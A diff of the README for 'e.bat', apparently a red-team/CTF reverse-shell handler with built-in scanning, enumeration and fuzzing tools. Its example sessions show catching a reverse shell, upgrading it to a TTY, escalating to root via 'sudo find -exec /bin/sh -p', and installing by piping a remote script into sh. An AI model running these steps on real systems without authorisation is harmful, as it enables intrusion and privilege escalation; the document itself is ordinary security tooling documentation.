@@ -1,7 +1,8 @@
 <div align="center">
 
-<img src="logo.png" width="200" alt="e.bat">
+<img src="banner.svg" width="100%" alt="e.bat banner">
 
+# e.bat
 
 ### One static Go binary. A complete CTF / red-team shell.
 
@@ -11,7 +12,11 @@
 [![Binary](https://img.shields.io/badge/binary-1%20file-db7f3f?style=for-the-badge)](https://github.com/ex6p/e.bat)
 [![Web](https://img.shields.io/badge/web%20UI-builtin-83c092?style=for-the-badge)](https://github.com/ex6p/e.bat)
 
-`REPL` &nbsp;·&nbsp; `sessions` &nbsp;·&nbsp; `PTY jobs` &nbsp;·&nbsp; `modules` &nbsp;·&nbsp; `web UI` &nbsp;·&nbsp; `native tools`
+<br>
+
+**`e.cat` gives you a real TTY — not a pipe.**
+
+`Ctrl+C` · `Ctrl+Z` · `fg` · `vi` · `top` · `su` · `sudo -i`
 
 </div>
 
@@ -19,39 +24,51 @@
 
 <div align="center">
 
-**`e.cat` gives you a real TTY — not a pipe.**
-
-A reverse shell through `e.bat` feels exactly like SSH: job control, `Ctrl+C`, `Ctrl+Z`, `fg`, `vi`, `top`, `su`, `sudo -i`.
+`REPL` &nbsp;·&nbsp; `sessions` &nbsp;·&nbsp; `PTY jobs` &nbsp;·&nbsp; `modules` &nbsp;·&nbsp; `web UI` &nbsp;·&nbsp; `native tools`
 
 </div>
+
+---
+
+## Quick start
+
+```bash
+curl -fsSL https://raw.githubusercontent.com/ex6p/e.bat/main/install.sh | sh
+e.bat
+```
 
 ```text
 e.bat$ > catch 4444
 e.bat$ > sh1
-[*] attached sh1  (Ctrl+G detach)
-
 www-data@osboxes:/home/www-data$ python3 -c 'import pty;pty.spawn("/bin/bash")'
 www-data@osboxes:/home/www-data$ ^Z
-[1]+  Stopped                 python3 -c 'import pty;pty.spawn("/bin/bash")'
+[1]+  Stopped
 www-data@osboxes:/home/www-data$ stty raw -echo; fg
 www-data@osboxes:/home/www-data$ reset
-www-data@osboxes:/home/www-data$ ssh-keygen
-Generating public/private ed25519 key pair.
+www-data@osboxes:/home/www-data$ id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
 ```
 
 ---
 
-## Contents
+## At a glance
 
-- [Why e.bat](#why-ebat)
-- [Install](#install)
-- [Native tools](#native-tools)
-- [Examples](#examples)
-- [Sessions](#sessions)
-- [Modules](#modules)
-- [Web UI](#web-ui)
-- [Build](#build)
-- [License](#license)
+<table>
+<tr>
+<td align="center" width="25%">
+<b>1</b><br>binary
+</td>
+<td align="center" width="25%">
+<b>0</b><br>runtime deps
+</td>
+<td align="center" width="25%">
+<b>9</b><br>isolated sessions
+</td>
+<td align="center" width="25%">
+<b>8</b><br>native tools
+</td>
+</tr>
+</table>
 
 ---
 
@@ -104,19 +121,14 @@ Same engine in the browser. Rectangular, colored, keyboard-friendly.
 
 ---
 
-## Install
-
-```bash
-curl -fsSL https://raw.githubusercontent.com/ex6p/e.bat/main/install.sh | sh
-```
-
-Installer detects OS/arch and package manager, creates `~/.e.bat/`, installs optional tools, falls back to source build.
+## Workflow
 
 ```text
---no-deps       skip dependencies
---build         force build from source
---dest <dir>    install destination
---uninstall     remove e.bat
+  connect                 enumerate               exploit                 loot
+┌───────────┐      ┌───────────────┐      ┌───────────────┐      ┌───────────────┐
+│ catch     │ ───▶ │ e.map / e.lse │ ───▶ │ use / run     │ ───▶ │ sessions /    │
+│ sh1..shN  │      │ e.pspy        │      │ e.gofuzzy     │      │ files / report│
+└───────────┘      └───────────────┘      └───────────────┘      └───────────────┘
 ```
 
 ---
@@ -149,7 +161,8 @@ e.bat$ > kill sh1
 
 ## Examples
 
-### 1. Reverse shell with a full TTY
+<details open>
+<summary><b>1. Reverse shell with a full TTY</b></summary>
 
 ```text
 e.bat$ > catch 4444
@@ -164,7 +177,10 @@ www-data@osboxes:/home/www-data$ sudo find . -exec /bin/sh -p \;
 uid=0(root) gid=0(root) groups=0(root)
 ```
 
-### 2. Port scan + service versions
+</details>
+
+<details>
+<summary><b>2. Port scan + service versions</b></summary>
 
 ```text
 e.bat$ > e.map -sV --top-ports 100 10.10.10.5
@@ -174,7 +190,10 @@ PORT     STATE SERVICE VERSION
 3306/tcp open  mysql   MySQL 5.7.32
 ```
 
-### 3. Process snooping
+</details>
+
+<details>
+<summary><b>3. Process snooping</b></summary>
 
 ```text
 e.bat$ > e.pspy
@@ -184,7 +203,10 @@ e.bat$ > e.pspy
 [19:31:02.140]   29402 root /usr/bin/tar czf /root/backup.tar.gz /var/www
 ```
 
-### 4. Linux Smart Enumeration
+</details>
+
+<details>
+<summary><b>4. Linux Smart Enumeration</b></summary>
 
 ```text
 e.bat$ > e.lse -l 1 -s fst,sud
@@ -199,7 +221,10 @@ User b1tfilder may run the following commands:
     (ALL) ALL
 ```
 
-### 5. Fuzzing
+</details>
+
+<details>
+<summary><b>5. Fuzzing</b></summary>
 
 ```text
 e.bat$ > e.gofuzzy -request req.txt -w /opt/SecLists/Discovery/Web-Content/common.txt -ac
@@ -208,7 +233,10 @@ e.bat$ > e.gofuzzy -request req.txt -w /opt/SecLists/Discovery/Web-Content/commo
 [19:35:12] backup       [403]
 ```
 
-### 6. Sessions
+</details>
+
+<details>
+<summary><b>6. Sessions</b></summary>
 
 ```text
 e.bat$ > session new s1
@@ -216,6 +244,8 @@ e.bat[s1]$ > set target 10.10.10.5
 e.bat[s1]$ > use gobuster
 e.bat[s1](gobuster)$ > run
 ```
+
+</details>
 
 ---
 
@@ -257,6 +287,19 @@ Rectangular, high-contrast Everforest theme with colored buttons.
 Tabs: **Console · Modules · Sessions · Jobs · Vars · Files · Docs · RevShell**
 
 ---
+
+## Install
+
+```bash
+curl -fsSL https://raw.githubusercontent.com/ex6p/e.bat/main/install.sh | sh
+```
+
+```text
+--no-deps       skip dependencies
+--build         force build from source
+--dest <dir>    install destination
+--uninstall     remove e.bat
+```
 
 ## Build
 
